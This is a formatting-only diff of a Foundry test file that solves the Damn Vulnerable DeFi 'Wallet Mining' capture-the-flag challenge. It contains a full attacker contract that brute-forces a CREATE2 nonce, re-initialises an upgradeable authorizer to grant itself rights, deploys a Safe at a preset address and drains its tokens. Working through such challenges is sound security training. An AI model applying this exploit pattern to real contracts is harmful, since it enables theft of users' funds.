@@ -9,7 +9,9 @@ import {SafeProxy} from "@safe-global/safe-smart-account/contracts/proxies/SafeP
 import {DamnValuableToken} from "../../src/DamnValuableToken.sol";
 import {WalletDeployer} from "../../src/wallet-mining/WalletDeployer.sol";
 import {
-    AuthorizerFactory, AuthorizerUpgradeable, TransparentProxy
+    AuthorizerFactory,
+    AuthorizerUpgradeable,
+    TransparentProxy
 } from "../../src/wallet-mining/AuthorizerFactory.sol";
 import {
     ICreateX,
@@ -84,10 +86,11 @@ contract WalletMiningChallenge is Test {
         aims[0] = USER_DEPOSIT_ADDRESS;
         // use deployCreate2 deploy AuthorizerFactory
         AuthorizerFactory authorizerFactory = AuthorizerFactory(
-            ICreateX(CREATEX_ADDRESS).deployCreate2({
-                salt: bytes32(keccak256("dvd.walletmining.authorizerfactory")),
-                initCode: type(AuthorizerFactory).creationCode
-            })
+            ICreateX(CREATEX_ADDRESS)
+                .deployCreate2({
+                    salt: bytes32(keccak256("dvd.walletmining.authorizerfactory")),
+                    initCode: type(AuthorizerFactory).creationCode
+                })
         );
         authorizer = AuthorizerUpgradeable(authorizerFactory.deployWithProxy(wards, aims, upgrader));
 
@@ -99,19 +102,20 @@ contract WalletMiningChallenge is Test {
             address(SAFE_SINGLETON_FACTORY_ADDRESS).call(bytes.concat(bytes32(""), type(Safe).creationCode));
         singletonCopy = Safe(payable(address(uint160(bytes20(returndata)))));
 
-        (success, returndata) =
-            address(SAFE_SINGLETON_FACTORY_ADDRESS).call(bytes.concat(bytes32(""), type(SafeProxyFactory).creationCode));
+        (success, returndata) = address(SAFE_SINGLETON_FACTORY_ADDRESS)
+            .call(bytes.concat(bytes32(""), type(SafeProxyFactory).creationCode));
         proxyFactory = SafeProxyFactory(address(uint160(bytes20(returndata))));
 
         // Deploy wallet deployer
         walletDeployer = WalletDeployer(
-            ICreateX(CREATEX_ADDRESS).deployCreate2({
-                salt: bytes32(keccak256("dvd.walletmining.walletdeployer")),
-                initCode: bytes.concat(
-                    type(WalletDeployer).creationCode,
-                    abi.encode(address(token), address(proxyFactory), address(singletonCopy), deployer) // constructor args are appended at the end of creation code
-                )
-            })
+            ICreateX(CREATEX_ADDRESS)
+                .deployCreate2({
+                    salt: bytes32(keccak256("dvd.walletmining.walletdeployer")),
+                    initCode: bytes.concat(
+                        type(WalletDeployer).creationCode,
+                        abi.encode(address(token), address(proxyFactory), address(singletonCopy), deployer) // constructor args are appended at the end of creation code
+                    )
+                })
         );
 
         // Set authorizer in wallet deployer
@@ -155,17 +159,15 @@ contract WalletMiningChallenge is Test {
 
     /**
      * CODE YOUR SOLUTION HERE
-     * 
+     *
      */
 
-     
     function test_walletMining() public checkSolvedByPlayer {
-        
-        WalletMiningAttacker attacker = new WalletMiningAttacker(token, authorizer, walletDeployer, proxyFactory, singletonCopy, user, userPrivateKey);
+        WalletMiningAttacker attacker = new WalletMiningAttacker(
+            token, authorizer, walletDeployer, proxyFactory, singletonCopy, user, userPrivateKey
+        );
         attacker.run(ward);
-   
     }
-
 
     /**
      * CHECKS SUCCESS CONDITIONS - DO NOT TOUCH
@@ -198,10 +200,6 @@ contract WalletMiningChallenge is Test {
     }
 }
 
-
-
-
-
 contract WalletMiningAttacker is Test {
     address constant USER_DEPOSIT_ADDRESS = 0xCe07CF30B540Bb84ceC5dA5547e1cb4722F9E496;
     uint256 constant DEPOSIT_TOKEN_AMOUNT = 20_000_000e18;
@@ -215,7 +213,15 @@ contract WalletMiningAttacker is Test {
     uint256 userPrivateKey;
     address immutable OWNER;
 
-    constructor(DamnValuableToken _token, AuthorizerUpgradeable _authorizer, WalletDeployer _walletDeployer, SafeProxyFactory _proxyFactory, Safe _singletonCopy, address _user, uint256 _userPrivateKey) {
+    constructor(
+        DamnValuableToken _token,
+        AuthorizerUpgradeable _authorizer,
+        WalletDeployer _walletDeployer,
+        SafeProxyFactory _proxyFactory,
+        Safe _singletonCopy,
+        address _user,
+        uint256 _userPrivateKey
+    ) {
         token = _token;
         authorizer = _authorizer;
         walletDeployer = _walletDeployer;
@@ -227,74 +233,56 @@ contract WalletMiningAttacker is Test {
     }
 
     function calculateNonce() public returns (uint256 nonce, bytes memory initializer) {
-        
         address[] memory owners = new address[](1);
         owners[0] = user;
         bytes memory initializer = abi.encodeWithSelector(
-            singletonCopy.setup.selector,owners,1,address(0),"",address(0),address(0),0,payable(address(0))
+            singletonCopy.setup.selector, owners, 1, address(0), "", address(0), address(0), 0, payable(address(0))
         );
         // 1.2 brute-force the nonce
         uint256 nonce;
         address safeProxy;
         // ("Found nonce:", 13)
         for (uint256 i = 0; i < type(uint256).max; i++) {
-            safeProxy =predictProxyAddress(initializer, i);
+            safeProxy = predictProxyAddress(initializer, i);
             if (safeProxy == USER_DEPOSIT_ADDRESS) {
                 nonce = i;
-                return(nonce,initializer);
+                return (nonce, initializer);
             }
         }
-        
     }
-     
+
     function predictProxyAddress(bytes memory initializer, uint256 Nonce) public view returns (address) {
         // use create2 to calculate the address
         bytes32 salt = keccak256(abi.encodePacked(keccak256(initializer), Nonce));
-        bytes memory deploymentData  = abi.encodePacked(
-        type(SafeProxy).creationCode, 
-        abi.encode(address(singletonCopy))
-    );
-        bytes32 hash = keccak256(
-            abi.encodePacked(
-                bytes1(0xff),
-                address(proxyFactory),
-                salt,
-                keccak256(deploymentData)
-            )
-        );
+        bytes memory deploymentData = abi.encodePacked(type(SafeProxy).creationCode, abi.encode(address(singletonCopy)));
+        bytes32 hash = keccak256(abi.encodePacked(bytes1(0xff), address(proxyFactory), salt, keccak256(deploymentData)));
         return address(uint160(uint256(hash)));
-
     }
 
-    
-       function _signTransactionUndTransfer() private {
+    function _signTransactionUndTransfer() private {
         // prepare the txHash and get signature
         uint256 nonce = singletonCopy.nonce();
-        bytes memory data = abi.encodeWithSelector(
-            token.transfer.selector,
-            user,
-            DEPOSIT_TOKEN_AMOUNT
-        );
-        bytes32 txHash = Safe(payable(USER_DEPOSIT_ADDRESS)).getTransactionHash(
-            address(token),0,data,Enum.Operation.Call,0,0,0,address(0),address(0),nonce
-        );
+        bytes memory data = abi.encodeWithSelector(token.transfer.selector, user, DEPOSIT_TOKEN_AMOUNT);
+        bytes32 txHash = Safe(payable(USER_DEPOSIT_ADDRESS))
+            .getTransactionHash(address(token), 0, data, Enum.Operation.Call, 0, 0, 0, address(0), address(0), nonce);
 
         (uint8 v, bytes32 r, bytes32 s) = vm.sign(userPrivateKey, txHash);
         bytes memory signature = abi.encodePacked(r, s, v);
 
-        // execute the tx, need the deployed safeproxy whose implmentation is safe 
-        Safe(payable(USER_DEPOSIT_ADDRESS)).execTransaction(
-            address(token),0,data,Enum.Operation.Call,0,0,0,address(0),payable(address(0)) ,signature
-        );
+        // execute the tx, need the deployed safeproxy whose implmentation is safe
+        Safe(payable(USER_DEPOSIT_ADDRESS))
+            .execTransaction(
+                address(token), 0, data, Enum.Operation.Call, 0, 0, 0, address(0), payable(address(0)), signature
+            );
     }
 
     function run(address ward) external {
         if (msg.sender != OWNER) revert();
-        
+
         // 1. need to find the nonce create the safeProxy contract (USER_DEPOSIT_ADDRESS)
-        // 1.1 make the initializer bytes 
-       (uint256 nonce, bytes memory initializer) = calculateNonce(); 
-       console2.log("nonce:", nonce);
+        // 1.1 make the initializer bytes
+        (uint256 nonce, bytes memory initializer) = calculateNonce();
+        console2.log("nonce:", nonce);
 
         // 2. call authorizer init to give player the authorization to deploy the safeProxy at USER_DEPOSIT_ADDRESS
         address[] memory wards = new address[](1);
@@ -306,11 +294,9 @@ contract WalletMiningAttacker is Test {
         // 3. deploy the safeProxy at USER_DEPOSIT_ADDRESS via walletDeployer.drop
         walletDeployer.drop(USER_DEPOSIT_ADDRESS, initializer, nonce);
 
-        
         //4.transfer the tokens from USER_DEPOSIT_ADDRESS to user account
         _signTransactionUndTransfer();
 
-        token.transfer(ward,token.balanceOf(address(this)));
+        token.transfer(ward, token.balanceOf(address(this)));
     }
-
 }
